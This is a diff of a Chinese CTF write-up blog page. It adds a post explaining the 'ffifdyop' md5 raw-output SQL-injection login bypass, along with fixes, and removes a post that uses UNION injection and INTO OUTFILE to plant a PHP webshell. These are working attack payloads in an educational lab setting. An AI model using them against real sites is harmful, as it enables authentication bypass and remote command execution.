@@ -3761,6 +3761,156 @@
     <div class="md-post__meta md-meta">
       <ul class="md-meta__list">
         <li class="md-meta__item">
+          <time datetime="2026-12-02 21:00:00+00:00">2026-12-02</time></li>
+        
+          <li class="md-meta__item">
+            分类于
+            
+              <a href="category/php/" class="md-meta__link">PHP</a>, 
+              <a href="category/web/" class="md-meta__link">Web</a>, 
+              <a href="category/sql%E6%B3%A8%E5%85%A5/" class="md-meta__link">SQL注入</a></li>
+        
+        
+          
+          <li class="md-meta__item">
+            
+              需要 2 分钟阅读时间
+            
+          </li>
+        
+        
+      </ul>
+      
+    </div>
+  </header>
+  <div class="md-post__content md-typeset">
+    <h2 id="md5-ffifdyop"><a class="toclink" href="php-ffifdyop-md5-login/">登录框写着“md5 加密很安全”——用 <code>ffifdyop</code> 拆掉它</a></h2>
+<blockquote>
+<p><strong>题目类型</strong>：<code>md5($pass, true)</code> 二进制输出导致的 SQL 注入</p>
+<p><strong>Flag</strong>：<code>CTF2{49ab32f0-d1d7-41e5-9640-7a31c83274db}</code></p>
+</blockquote>
+<hr />
+<h3 id="_1"><a class="toclink" href="php-ffifdyop-md5-login/#_1">题目现象</a></h3>
+<p><strong>一个登录页面，只要 <code>password</code> 一个参数。源码里只有一句提示：</strong></p>
+<div class="language-html highlight"><pre><span></span><code><span id="__span-0-1"><a id="__codelineno-0-1" name="__codelineno-0-1" href="#__codelineno-0-1"></a><span class="cm">&lt;!--        md5加密，很安全！--&gt;</span>
+</span></code></pre></div>
+<p><strong>这句话本身就是出题人的嘲讽。</strong>md5 “安全”的前提是它只用来存哈希，<strong>但如果这个哈希被直接拼进 SQL，就不安全了。</strong></p>
+<hr />
+<h3 id="payload"><a class="toclink" href="php-ffifdyop-md5-login/#payload">Payload</a></h3>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-1-1"><a id="__codelineno-1-1" name="__codelineno-1-1" href="#__codelineno-1-1"></a>password=ffifdyop
+</span></code></pre></div>
+<p><strong>直接登录成功，拿到 flag。</strong></p>
+<hr />
+<h3 id="_2"><a class="toclink" href="php-ffifdyop-md5-login/#_2">原理</a></h3>
+<h4 id="php-md5"><a class="toclink" href="php-ffifdyop-md5-login/#php-md5">第一步：php 的 md5 有两个模式</a></h4>
+<div class="language-php highlight"><pre><span></span><code><span id="__span-2-1"><a id="__codelineno-2-1" name="__codelineno-2-1" href="#__codelineno-2-1"></a><span class="x">md5("ffifdyop")        // 276f722736c95d99e921722cf9ed621c   （十六进制字符串）</span>
+</span><span id="__span-2-2"><a id="__codelineno-2-2" name="__codelineno-2-2" href="#__codelineno-2-2"></a><span class="x">md5("ffifdyop", true)  // "'or'6\xc9]\x99\xe9!r,\xf9\xedb\x1c" （原始二进制）</span>
+</span></code></pre></div>
+<p><strong>第二个参数 <code>true</code> 时，返回的是 16 字节的</strong>原始二进制<strong>，不是 32 位十六进制。</strong></p>
+<h4 id="16-or6"><a class="toclink" href="php-ffifdyop-md5-login/#16-or6">第二步：这 16 字节里有 <code>'or'6</code></a></h4>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-3-1"><a id="__codelineno-3-1" name="__codelineno-3-1" href="#__codelineno-3-1"></a>' o r ' 6 \xc9 ] \x99 ...
+</span></code></pre></div>
+<p><strong>前六个字节是 <code>'or'6</code>——刚好是一个能闭合引号的注入片段。</strong></p>
+<h4 id="sql"><a class="toclink" href="php-ffifdyop-md5-login/#sql">第三步：拼进 SQL 长这样</a></h4>
+<p><strong>假设后端代码是：</strong></p>
+<div class="language-php highlight"><pre><span></span><code><span id="__span-4-1"><a id="__codelineno-4-1" name="__codelineno-4-1" href="#__codelineno-4-1"></a><span class="x">$pass = md5($_POST['password'], true);</span>
+</span><span id="__span-4-2"><a id="__codelineno-4-2" name="__codelineno-4-2" href="#__codelineno-4-2"></a><span class="x">$sql  = "SELECT * FROM users WHERE password = '$pass'";</span>
+</span></code></pre></div>
+<p><strong>代入 <code>ffifdyop</code> 后：</strong></p>
+<div class="language-sql highlight"><pre><span></span><code><span id="__span-5-1"><a id="__codelineno-5-1" name="__codelineno-5-1" href="#__codelineno-5-1"></a><span class="k">SELECT</span><span class="w"> </span><span class="o">*</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">users</span><span class="w"> </span><span class="k">WHERE</span><span class="w"> </span><span class="n">password</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s1">''</span><span class="k">or</span><span class="s1">'6\xc9]\x99...'</span>
+</span></code></pre></div>
+<p><strong>拆开看：</strong></p>
+<div class="language-sql highlight"><pre><span></span><code><span id="__span-6-1"><a id="__codelineno-6-1" name="__codelineno-6-1" href="#__codelineno-6-1"></a><span class="n">password</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s1">''</span><span class="w">        </span><span class="err">←</span><span class="w"> </span><span class="err">空字符串</span>
+</span><span id="__span-6-2"><a id="__codelineno-6-2" name="__codelineno-6-2" href="#__codelineno-6-2"></a><span class="k">or</span><span class="w"> </span><span class="s1">'6\xc9...'</span><span class="w">        </span><span class="err">←</span><span class="w"> </span><span class="err">非零字符串，布尔为真</span>
+</span></code></pre></div>
+<p><strong><code>'' or 非零字符串</code> → 永真 → 查出第一条用户 → 登录成功。</strong></p>
+<hr />
+<h3 id="ffifdyop"><a class="toclink" href="php-ffifdyop-md5-login/#ffifdyop">为什么偏偏是 ffifdyop</a></h3>
+<p><strong>不是随便一个字符串都行。</strong>要同时满足：</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-7-1"><a id="__codelineno-7-1" name="__codelineno-7-1" href="#__codelineno-7-1"></a>① 它的 md5 原始二进制里，要出现 ' 或 " 来闭合引号
+</span><span id="__span-7-2"><a id="__codelineno-7-2" name="__codelineno-7-2" href="#__codelineno-7-2"></a>② 闭合之后还要凑出 or 和一个恒真表达式
+</span></code></pre></div>
+<p><strong><code>ffifdyop</code> 是经过筛选出来的一个特例，</strong>它的 md5 原始字节：</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-8-1"><a id="__codelineno-8-1" name="__codelineno-8-1" href="#__codelineno-8-1"></a>27 6f 72 27 36 c9 5d 99 e9 21 72 2c f9 ed 62 1c
+</span><span id="__span-8-2"><a id="__codelineno-8-2" name="__codelineno-8-2" href="#__codelineno-8-2"></a>'  o  r  '  6  ...
+</span></code></pre></div>
+<p><strong>这是公开的、被反复使用的经典值，记住它就行。</strong></p>
+<hr />
+<table>
+<thead>
+<tr>
+<th>写法</th>
+<th>返回值</th>
+<th>能否注入</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>md5($p)</code></td>
+<td>32 位十六进制，只有 <code>0-9a-f</code></td>
+<td>不含引号，<strong>不能</strong></td>
+</tr>
+<tr>
+<td><code>md5($p, true)</code></td>
+<td>16 字节原始二进制，可能含 <code>'</code>、<code>"</code></td>
+<td><strong>可能</strong></td>
+</tr>
+<tr>
+<td><code>password_hash()</code></td>
+<td><code>$2y$10$...</code>，含 <code>$</code> <code>.</code> <code>/</code></td>
+<td>需另找绕过</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h3 id="_3"><a class="toclink" href="php-ffifdyop-md5-login/#_3">修复方式</a></h3>
+<p><strong>三层，任何一层做对都能挡住：</strong></p>
+<div class="language-php highlight"><pre><span></span><code><span id="__span-9-1"><a id="__codelineno-9-1" name="__codelineno-9-1" href="#__codelineno-9-1"></a><span class="x">// ① 不要用 md5 存密码</span>
+</span><span id="__span-9-2"><a id="__codelineno-9-2" name="__codelineno-9-2" href="#__codelineno-9-2"></a><span class="x">$hash = password_hash($password, PASSWORD_DEFAULT);</span>
+</span><span id="__span-9-3"><a id="__codelineno-9-3" name="__codelineno-9-3" href="#__codelineno-9-3"></a><span class="x">password_verify($password, $hash);</span>
+</span><span id="__span-9-4"><a id="__codelineno-9-4" name="__codelineno-9-4" href="#__codelineno-9-4"></a>
+</span><span id="__span-9-5"><a id="__codelineno-9-5" name="__codelineno-9-5" href="#__codelineno-9-5"></a><span class="x">// ② 必须用参数化查询，绝不拼字符串</span>
+</span><span id="__span-9-6"><a id="__codelineno-9-6" name="__codelineno-9-6" href="#__codelineno-9-6"></a><span class="x">$stmt = $pdo-&gt;prepare("SELECT * FROM users WHERE username = ?");</span>
+</span><span id="__span-9-7"><a id="__codelineno-9-7" name="__codelineno-9-7" href="#__codelineno-9-7"></a><span class="x">$stmt-&gt;execute([$username]);</span>
+</span><span id="__span-9-8"><a id="__codelineno-9-8" name="__codelineno-9-8" href="#__codelineno-9-8"></a>
+</span><span id="__span-9-9"><a id="__codelineno-9-9" name="__codelineno-9-9" href="#__codelineno-9-9"></a><span class="x">// ③ 就算非用 md5，也别用 raw 模式</span>
+</span><span id="__span-9-10"><a id="__codelineno-9-10" name="__codelineno-9-10" href="#__codelineno-9-10"></a><span class="x">md5($password)   // false 或不传第二个参数，返回值只含十六进制字符</span>
+</span></code></pre></div>
+<p><strong>根因不是 md5 弱，是“把哈希当可信数据拼进 SQL”。</strong>参数化查询能挡住所有注入，<strong>不管哈希长什么样。</strong></p>
+<hr />
+<details class="note">
+<summary>验证脚本</summary>
+<div class="language-python highlight"><pre><span></span><code><span id="__span-10-1"><a id="__codelineno-10-1" name="__codelineno-10-1" href="#__codelineno-10-1"></a><span class="kn">import</span><span class="w"> </span><span class="nn">hashlib</span>
+</span><span id="__span-10-2"><a id="__codelineno-10-2" name="__codelineno-10-2" href="#__codelineno-10-2"></a>
+</span><span id="__span-10-3"><a id="__codelineno-10-3" name="__codelineno-10-3" href="#__codelineno-10-3"></a><span class="n">s</span> <span class="o">=</span> <span class="s2">"ffifdyop"</span>
+</span><span id="__span-10-4"><a id="__codelineno-10-4" name="__codelineno-10-4" href="#__codelineno-10-4"></a><span class="nb">print</span><span class="p">(</span><span class="s2">"hex :"</span><span class="p">,</span> <span class="n">hashlib</span><span class="o">.</span><span class="n">md5</span><span class="p">(</span><span class="n">s</span><span class="o">.</span><span class="n">encode</span><span class="p">())</span><span class="o">.</span><span class="n">hexdigest</span><span class="p">())</span>
+</span><span id="__span-10-5"><a id="__codelineno-10-5" name="__codelineno-10-5" href="#__codelineno-10-5"></a><span class="nb">print</span><span class="p">(</span><span class="s2">"raw :"</span><span class="p">,</span> <span class="nb">bytes</span><span class="o">.</span><span class="n">fromhex</span><span class="p">(</span><span class="n">hashlib</span><span class="o">.</span><span class="n">md5</span><span class="p">(</span><span class="n">s</span><span class="o">.</span><span class="n">encode</span><span class="p">())</span><span class="o">.</span><span class="n">hexdigest</span><span class="p">()))</span>
+</span></code></pre></div>
+<p>输出：</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-11-1"><a id="__codelineno-11-1" name="__codelineno-11-1" href="#__codelineno-11-1"></a>hex : 276f722736c95d99e921722cf9ed621c
+</span><span id="__span-11-2"><a id="__codelineno-11-2" name="__codelineno-11-2" href="#__codelineno-11-2"></a>raw : b"'or'6\xc9]\x99\xe9!r,\xf9\xedb\x1c"
+</span></code></pre></div>
+</details>
+<details class="note">
+<summary>判断这类题的顺序</summary>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-12-1"><a id="__codelineno-12-1" name="__codelineno-12-1" href="#__codelineno-12-1"></a>① 看到 md5 + 登录框 + SQL     → 想 ffifdyop
+</span><span id="__span-12-2"><a id="__codelineno-12-2" name="__codelineno-12-2" href="#__codelineno-12-2"></a>② 看到 md5(..., true) 或在源码里看到第三个参数 → 基本确定
+</span><span id="__span-12-3"><a id="__codelineno-12-3" name="__codelineno-12-3" href="#__codelineno-12-3"></a>③ 不确定时直接试 password=ffifdyop，成本一条请求
+</span><span id="__span-12-4"><a id="__codelineno-12-4" name="__codelineno-12-4" href="#__codelineno-12-4"></a>④ 试了不对，再回头看是不是 0e 弱类型
+</span></code></pre></div>
+<p><strong>一句总结：<code>md5()</code> 默认是安全的十六进制，<code>md5(..., true)</code> 给的是</strong>任意字节<strong>——任意字节能干的事，就包括 SQL 注入。</strong></p>
+</details>
+    
+    
+  </div>
+</article>
+      
+        <article class="md-post md-post--excerpt">
+  <header class="md-post__header">
+    
+    <div class="md-post__meta md-meta">
+      <ul class="md-meta__list">
+        <li class="md-meta__item">
           <time datetime="2026-12-02 20:30:00+00:00">2026-12-02</time></li>
         
           <li class="md-meta__item">
@@ -5468,179 +5618,6 @@
 <p><strong>那是干扰项。</strong>flag 在文件里，不在数据库里。</p>
 <p><strong>④ 忘了 <code>LIBXML_NOENT</code></strong></p>
 <p>源码里 <code>loadXML($xmlfile, LIBXML_NOENT | LIBXML_DTDLOAD)</code> —— 少了 <code>LIBXML_NOENT</code> 实体不会被替换，你只能看到 <code>&amp;x;</code> 本身。</p>
-</details>
-    
-    
-  </div>
-</article>
-      
-        <article class="md-post md-post--excerpt">
-  <header class="md-post__header">
-    
-    <div class="md-post__meta md-meta">
-      <ul class="md-meta__list">
-        <li class="md-meta__item">
-          <time datetime="2026-11-20 16:15:00+00:00">2026-11-20</time></li>
-        
-          <li class="md-meta__item">
-            分类于
-            
-              <a href="category/sql%E6%B3%A8%E5%85%A5/" class="md-meta__link">SQL注入</a>, 
-              <a href="category/web/" class="md-meta__link">Web</a></li>
-        
-        
-          
-          <li class="md-meta__item">
-            
-              需要 2 分钟阅读时间
-            
-          </li>
-        
-        
-      </ul>
-      
-    </div>
-  </header>
-  <div class="md-post__content md-typeset">
-    <h2 id="flag-shell"><a class="toclink" href="myctf-stellar-archive-sqli/">星辉魔女名鉴 — 库里没有 flag，那就写一个 shell 进去</a></h2>
-<blockquote>
-<p><strong>题目类型</strong>：SQL 注入 — <code>INTO OUTFILE</code> 写文件 getshell</p>
-<p><strong>Flag</strong>：<code>MYCTF{9f2c7a41-6d3b-4e85-b0a7-1c8f4d2e6b93}</code></p>
-</blockquote>
-<hr />
-<h3 id="_1"><a class="toclink" href="myctf-stellar-archive-sqli/#_1">题目概述</a></h3>
-<p>页面底部有个“终端”入口，进去是一块维护控制台。<strong>提示是日语的，先翻译：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-0-1"><a id="__codelineno-0-1" name="__codelineno-0-1" href="#__codelineno-0-1"></a>$ archive --status
-</span><span id="__span-0-2"><a id="__codelineno-0-2" name="__codelineno-0-2" href="#__codelineno-0-2"></a>[ ok ] 名鑑検索サービス: alive
-</span><span id="__span-0-3"><a id="__codelineno-0-3" name="__codelineno-0-3" href="#__codelineno-0-3"></a>[warn] 端末リリース 2.4.1 (legacy ・ 未統合フロント)
-</span><span id="__span-0-4"><a id="__codelineno-0-4" name="__codelineno-0-4" href="#__codelineno-0-4"></a>
-</span><span id="__span-0-5"><a id="__codelineno-0-5" name="__codelineno-0-5" href="#__codelineno-0-5"></a>$ archive --storage
-</span><span id="__span-0-6"><a id="__codelineno-0-6" name="__codelineno-0-6" href="#__codelineno-0-6"></a>[info] エクスポート一時領域: /io/（書き込みは export 機能の実装後）
-</span><span id="__span-0-7"><a id="__codelineno-0-7" name="__codelineno-0-7" href="#__codelineno-0-7"></a>[info] 検索サービス本体は名鑑フロントから未接続
-</span></code></pre></div>
-<p><strong>翻译过来关键的就一行：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-1-1"><a id="__codelineno-1-1" name="__codelineno-1-1" href="#__codelineno-1-1"></a>导出临时区域：/io/（写入需在 export 功能实现后）
-</span></code></pre></div>
-<p><strong>这句话等于提前告诉你：</strong><code>/io/</code> 目录可写<strong>。</strong>后面所有操作都是围着这一句展开的。**</p>
-<hr />
-<h3 id="_2"><a class="toclink" href="myctf-stellar-archive-sqli/#_2">解题过程</a></h3>
-<h4 id="step-1"><a class="toclink" href="myctf-stellar-archive-sqli/#step-1">Step 1：找注入点</a></h4>
-<p><strong>页面有个筛选框，输入 <code>rarity &gt;= 3</code> 会返回一段 JSON，里面把拼好的 SQL 也打出来了：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-2-1"><a id="__codelineno-2-1" name="__codelineno-2-1" href="#__codelineno-2-1"></a>SELECT id, name, title, rarity, element, sig FROM witches WHERE rarity &gt;= 3 ORDER BY id ASC
-</span></code></pre></div>
-<p><strong>输一个单引号（<code>'</code>），报错——注入点确认。</strong></p>
-<h4 id="step-2"><a class="toclink" href="myctf-stellar-archive-sqli/#step-2">Step 2：确定列数</a></h4>
-<p><strong>原查询是 6 个字段（id, name, title, rarity, element, sig），所以 UNION 也要 6 列：</strong></p>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-3-1"><a id="__codelineno-3-1" name="__codelineno-3-1" href="#__codelineno-3-1"></a><span class="mi">0</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="mi">2</span><span class="p">,</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span>
-</span></code></pre></div>
-<p><strong>能正常返回，说明列数对上了。</strong></p>
-<h4 id="step-3"><a class="toclink" href="myctf-stellar-archive-sqli/#step-3">Step 3：爆库表列</a></h4>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-4-1"><a id="__codelineno-4-1" name="__codelineno-4-1" href="#__codelineno-4-1"></a><span class="mi">6</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="n">GROUP_CONCAT</span><span class="p">(</span><span class="k">TABLE_NAME</span><span class="p">),</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">INFORMATION_SCHEMA</span><span class="p">.</span><span class="n">TABLES</span><span class="c1">-- -</span>
-</span></code></pre></div>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-5-1"><a id="__codelineno-5-1" name="__codelineno-5-1" href="#__codelineno-5-1"></a><span class="mi">6</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="n">GROUP_CONCAT</span><span class="p">(</span><span class="k">COLUMN_NAME</span><span class="p">),</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">INFORMATION_SCHEMA</span><span class="p">.</span><span class="n">COLUMNS</span><span class="w"> </span><span class="k">WHERE</span><span class="w"> </span><span class="k">TABLE_NAME</span><span class="o">=</span><span class="s1">'archive_notes'</span><span class="c1">-- -</span>
-</span></code></pre></div>
-<p><strong><code>-- -</code> 是注释掉后面原来的 <code>ORDER BY id ASC</code>（注意 <code>--</code> 后面必须有一个空格）。</strong></p>
-<p><strong>扫出来的表里，与题目相关的就两张：<code>witches</code>（正常数据）和 <code>archive_notes</code>（看起来像隐藏内容）。</strong></p>
-<h4 id="step-4flag"><a class="toclink" href="myctf-stellar-archive-sqli/#step-4flag">Step 4：库里的“flag”是假的</a></h4>
-<p><strong>读 <code>archive_notes</code>，看到这么一条：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-6-1"><a id="__codelineno-6-1" name="__codelineno-6-1" href="#__codelineno-6-1"></a>封存样本（校验用，非本季名鉴凭证）：MYCTF{d3c0y_4rch1v3_n0t3_d0_n0t_submit}
-</span></code></pre></div>
-<p><strong>注意它自己写着 <code>d3c0y_..._d0_n0t_submit</code>——</strong>这是<strong>诱饵</strong>，交上去就是错的。**</p>
-<p><strong>这题的 flag 不在数据库里。</strong></p>
-<h4 id="step-5"><a class="toclink" href="myctf-stellar-archive-sqli/#step-5">Step 5：看看能不能写文件</a></h4>
-<p><strong>既然提示说 <code>/io/</code> 可写，先确认数据库的写权限目录：</strong></p>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-7-1"><a id="__codelineno-7-1" name="__codelineno-7-1" href="#__codelineno-7-1"></a><span class="mi">6</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="o">@@</span><span class="n">secure_file_priv</span><span class="p">,</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span><span class="c1">-- -</span>
-</span></code></pre></div>
-<p><strong>返回：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-8-1"><a id="__codelineno-8-1" name="__codelineno-8-1" href="#__codelineno-8-1"></a>/var/www/html/io/
-</span></code></pre></div>
-<p><strong><code>@@secure_file_priv</code> 就是 MySQL/MariaDB 允许 <code>INTO OUTFILE</code> 写入的目录——和终端里那行提示</strong>完全对上<strong>了。</strong></p>
-<p><strong>这说明出题人是故意把这条路留给你。</strong></p>
-<h4 id="step-6-webshell"><a class="toclink" href="myctf-stellar-archive-sqli/#step-6-webshell">Step 6：写一个 webshell</a></h4>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-9-1"><a id="__codelineno-9-1" name="__codelineno-9-1" href="#__codelineno-9-1"></a><span class="n">rarity</span><span class="w"> </span><span class="o">&gt;=</span><span class="w"> </span><span class="mi">6</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="s1">'&lt;?php system($_GET[0]);?&gt;'</span><span class="p">,</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span><span class="w"> </span><span class="k">INTO</span><span class="w"> </span><span class="n">OUTFILE</span><span class="w"> </span><span class="s1">'/var/www/html/io/C.php'</span><span class="c1">-- -</span>
-</span></code></pre></div>
-<p><strong>几个必须注意的地方：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-10-1"><a id="__codelineno-10-1" name="__codelineno-10-1" href="#__codelineno-10-1"></a>① 路径用 @@secure_file_priv 给的那个，不能写别处
-</span><span id="__span-10-2"><a id="__codelineno-10-2" name="__codelineno-10-2" href="#__codelineno-10-2"></a>② INTO OUTFILE 不能覆盖已存在的文件（第一次写才成功，重写要换文件名）
-</span><span id="__span-10-3"><a id="__codelineno-10-3" name="__codelineno-10-3" href="#__codelineno-10-3"></a>③ 引号要小心：MySQL 写入时会把 " 转义成 \"，
-</span><span id="__span-10-4"><a id="__codelineno-10-4" name="__codelineno-10-4" href="#__codelineno-10-4"></a>   一旦变成 $_GET[\"cmd\"] 就是 PHP 语法错误 → 页面 500
-</span><span id="__span-10-5"><a id="__codelineno-10-5" name="__codelineno-10-5" href="#__codelineno-10-5"></a>④ 所以用 $_GET[0] 这种不带引号的写法最保险
-</span></code></pre></div>
-<p><strong>访问：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-11-1"><a id="__codelineno-11-1" name="__codelineno-11-1" href="#__codelineno-11-1"></a>/io/C.php?0=cat%20/flag
-</span></code></pre></div>
-<p><strong>得到：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-12-1"><a id="__codelineno-12-1" name="__codelineno-12-1" href="#__codelineno-12-1"></a>MYCTF{9f2c7a41-6d3b-4e85-b0a7-1c8f4d2e6b93}
-</span></code></pre></div>
-<hr />
-<table>
-<thead>
-<tr>
-<th>关键点</th>
-<th>说明</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td>注入点</td>
-<td>筛选条件 <code>rarity</code>，单引号报错确认</td>
-</tr>
-<tr>
-<td>列数</td>
-<td>原查询 6 列，UNION 也要 6 列</td>
-</tr>
-<tr>
-<td>注释</td>
-<td><code>-- -</code>（<code>--</code> 后必须空格），用来吃掉 <code>ORDER BY</code></td>
-</tr>
-<tr>
-<td>提示的价值</td>
-<td>终端已告知 <code>/io/</code> 可写</td>
-</tr>
-<tr>
-<td>写权限目录</td>
-<td><code>@@secure_file_priv</code> = <code>/var/www/html/io/</code>，与提示吻合</td>
-</tr>
-<tr>
-<td>写 shell</td>
-<td><code>INTO OUTFILE</code> + <code>$_GET[0]</code>（避开引号转义）</td>
-</tr>
-<tr>
-<td>诱饵</td>
-<td><code>archive_notes</code> 里的 <code>d3c0y_...</code> 是假的，别交</td>
-</tr>
-</tbody>
-</table>
-<hr />
-<details class="note">
-<summary>完整流程</summary>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-13-1"><a id="__codelineno-13-1" name="__codelineno-13-1" href="#__codelineno-13-1"></a><span class="c1">-- ① 确认列数</span>
-</span><span id="__span-13-2"><a id="__codelineno-13-2" name="__codelineno-13-2" href="#__codelineno-13-2"></a><span class="mi">0</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="mi">2</span><span class="p">,</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span>
-</span><span id="__span-13-3"><a id="__codelineno-13-3" name="__codelineno-13-3" href="#__codelineno-13-3"></a>
-</span><span id="__span-13-4"><a id="__codelineno-13-4" name="__codelineno-13-4" href="#__codelineno-13-4"></a><span class="c1">-- ② 爆表</span>
-</span><span id="__span-13-5"><a id="__codelineno-13-5" name="__codelineno-13-5" href="#__codelineno-13-5"></a><span class="mi">6</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="n">GROUP_CONCAT</span><span class="p">(</span><span class="k">TABLE_NAME</span><span class="p">),</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">INFORMATION_SCHEMA</span><span class="p">.</span><span class="n">TABLES</span><span class="c1">-- -</span>
-</span><span id="__span-13-6"><a id="__codelineno-13-6" name="__codelineno-13-6" href="#__codelineno-13-6"></a>
-</span><span id="__span-13-7"><a id="__codelineno-13-7" name="__codelineno-13-7" href="#__codelineno-13-7"></a><span class="c1">-- ③ 看写权限目录</span>
-</span><span id="__span-13-8"><a id="__codelineno-13-8" name="__codelineno-13-8" href="#__codelineno-13-8"></a><span class="mi">6</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="o">@@</span><span class="n">secure_file_priv</span><span class="p">,</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span><span class="c1">-- -</span>
-</span><span id="__span-13-9"><a id="__codelineno-13-9" name="__codelineno-13-9" href="#__codelineno-13-9"></a>
-</span><span id="__span-13-10"><a id="__codelineno-13-10" name="__codelineno-13-10" href="#__codelineno-13-10"></a><span class="c1">-- ④ 写 shell</span>
-</span><span id="__span-13-11"><a id="__codelineno-13-11" name="__codelineno-13-11" href="#__codelineno-13-11"></a><span class="n">rarity</span><span class="w"> </span><span class="o">&gt;=</span><span class="w"> </span><span class="mi">6</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="s1">'&lt;?php system($_GET[0]);?&gt;'</span><span class="p">,</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span><span class="w"> </span><span class="k">INTO</span><span class="w"> </span><span class="n">OUTFILE</span><span class="w"> </span><span class="s1">'/var/www/html/io/C.php'</span><span class="c1">-- -</span>
-</span></code></pre></div>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-14-1"><a id="__codelineno-14-1" name="__codelineno-14-1" href="#__codelineno-14-1"></a>访问：/io/C.php?0=cat /flag
-</span></code></pre></div>
-</details>
-<details class="note">
-<summary>这题踩的坑</summary>
-<p><strong>① <code>INFORMATION_SCHAME</code> 拼错</strong></p>
-<p>是 <code>INFORMATION_SCHEMA</code>。<strong>拼错不会报注入失败，只会返回空——很容易误判成“表不存在”。</strong></p>
-<p><strong>② 忘了 <code>-- -</code> 注释</strong></p>
-<p>后面那句 <code>ORDER BY id ASC</code> 还在，UNION 的结果会被排序吞掉，看起来像“没插进去”。</p>
-<p><strong>③ 双引号被 MySQL 转义</strong></p>
-<p><code>$_GET["cmd"]</code> 写进文件会变成 <code>$_GET[\"cmd\"]</code>，PHP 直接语法错误。<strong>用 <code>$_GET[0]</code> 或 <code>$_GET[cmd]</code>。</strong></p>
-<p><strong>④ 反复往同一个文件名写</strong></p>
-<p><code>INTO OUTFILE</code> 不允许覆盖已存在文件。<strong>写失败就换个名字（C.php → D.php）。</strong></p>
-<p><strong>⑤ 交了诱饵 flag</strong></p>
-<p><code>archive_notes</code> 里那条自己写着 <code>d0_n0t_submit</code>。<strong>库里没有真 flag，必须有写文件这一步。</strong></p>
 </details>
     
     
